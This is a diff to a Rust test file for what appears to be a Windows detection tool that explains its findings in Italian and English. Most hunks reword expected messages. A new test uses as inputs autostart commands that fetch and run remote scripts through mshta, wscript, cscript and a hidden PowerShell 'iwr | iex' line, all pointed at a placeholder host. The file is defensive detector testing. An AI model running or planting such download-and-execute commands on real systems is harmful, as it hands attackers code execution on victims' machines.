@@ -217,13 +217,13 @@ fn every_rule_says_what_happened() {
         ),
         (
             process(RuleId::SuspiciousPowershell, 2),
-            "PowerShell ha eseguito un comando nascosto, codificato, oppure che scarica ed esegue qualcosa.",
-            "PowerShell ran a command that is hidden, encoded, or that downloads and runs something.",
+            "Un comando di PowerShell chiede di nascondere la finestra, è scritto in forma codificata oppure chiede di scaricare ed eseguire qualcosa.",
+            "A PowerShell command asks to hide its window, is written in encoded form, or asks to download and run something.",
         ),
         (
             medium(RuleId::YaraMatch, file()),
-            "Il contenuto di “setup.exe” somiglia a quello di programmi malevoli noti.",
-            "The content of “setup.exe” resembles that of known malicious programs.",
+            "Il contenuto di “setup.exe” corrisponde a una regola che descrive programmi sospetti.",
+            "The content of “setup.exe” matches a rule that describes suspicious programs.",
         ),
         (
             process(RuleId::UnsignedUnusualFolder, 3),
@@ -232,8 +232,8 @@ fn every_rule_says_what_happened() {
         ),
         (
             named(medium(RuleId::RecurringDetection, Subject::Defender), "Trojan:Win32/Demo"),
-            "Defender ha bloccato “Trojan:Win32/Demo” almeno tre volte in 30 giorni: qualcosa potrebbe farlo tornare.",
-            "Defender blocked “Trojan:Win32/Demo” at least three times in 30 days: something may be bringing it back.",
+            "Defender ha rilevato “Trojan:Win32/Demo” almeno tre volte in 30 giorni: qualcosa potrebbe farlo tornare.",
+            "Defender detected “Trojan:Win32/Demo” at least three times in 30 days: something may be bringing it back.",
         ),
     ];
 
@@ -464,7 +464,7 @@ fn what_is_missing_is_said_to_be_unknown() {
         "Un programma sconosciuto, che non è firmato, ha avviato un programma sconosciuto, uno \
          strumento di Windows spesso sfruttato dai malware. 1 secondo dopo, è stato creato un \
          avvio automatico, “sconosciuto”, per un programma sconosciuto, che non è firmato. \
-         1 secondo dopo, Defender ha bloccato una minaccia sconosciuta almeno tre volte in 30 \
+         1 secondo dopo, Defender ha rilevato una minaccia sconosciuta almeno tre volte in 30 \
          giorni: qualcosa potrebbe farlo tornare. C'è un altro indizio nei dettagli."
     );
     assert!(
@@ -477,7 +477,7 @@ fn what_is_missing_is_said_to_be_unknown() {
         english.summary,
         "An unknown program, which is not signed, started an unknown program, a Windows tool that \
          malware often misuses. 1 second later, an unknown program, which is not signed, was set \
-         to start by itself as “unknown”. 1 second later, Defender blocked an unknown threat at \
+         to start by itself as “unknown”. 1 second later, Defender detected an unknown threat at \
          least three times in 30 days: something may be bringing it back. There is one more clue \
          in the details."
     );
@@ -828,5 +828,51 @@ fn names_given_by_a_source_lose_personal_data() {
                 "{detail}"
             );
         }
+    }
+}
+
+#[test]
+fn an_address_handed_to_a_script_host_is_not_called_hidden() {
+    let summary = |command: &str, change: Change, language: Language| {
+        let auto = Subject::Autostart(entry("Updater", command, None));
+        let one = changed(
+            clue(RuleId::AutostartHiddenInterpreter, Weight::Medium, 0, auto),
+            change,
+        );
+        explain(&finding(vec![one], Vec::new()), &context(language)).summary
+    };
+    for command in [
+        "mshta http://example.invalid/a.hta",
+        r#""C:\Windows\System32\WSCRIPT.EXE" //B "https://example.invalid/a.js""#,
+        "cmd /c start mshta.exe https://example.invalid/a",
+        "cscript //nologo http://example.invalid/a.vbs",
+    ] {
+        assert_eq!(
+            summary(command, Change::Added, Language::Italian),
+            "È stato creato un avvio automatico, “Updater”, che passa un indirizzo Internet a un programma di Windows che esegue script.",
+            "{command}"
+        );
+        assert_eq!(
+            summary(command, Change::Present, Language::Italian),
+            "C'è un avvio automatico, “Updater”, che passa un indirizzo Internet a un programma di Windows che esegue script.",
+        );
+        assert_eq!(
+            summary(command, Change::Added, Language::English),
+            "A program was set to start by itself, “Updater”, handing an internet address to a Windows program that runs scripts.",
+        );
+        assert_eq!(
+            summary(command, Change::Present, Language::English),
+            "A program is set to start by itself, “Updater”, handing an internet address to a Windows program that runs scripts.",
+        );
+    }
+    for command in [
+        "powershell -w hidden -c iwr http://example.invalid/a | iex",
+        "mshta vbscript:Execute(1)",
+        "curl http://example.invalid/a & wscript a.js",
+    ] {
+        assert!(
+            summary(command, Change::Added, Language::English).contains("hidden or downloaded"),
+            "{command}"
+        );
     }
 }
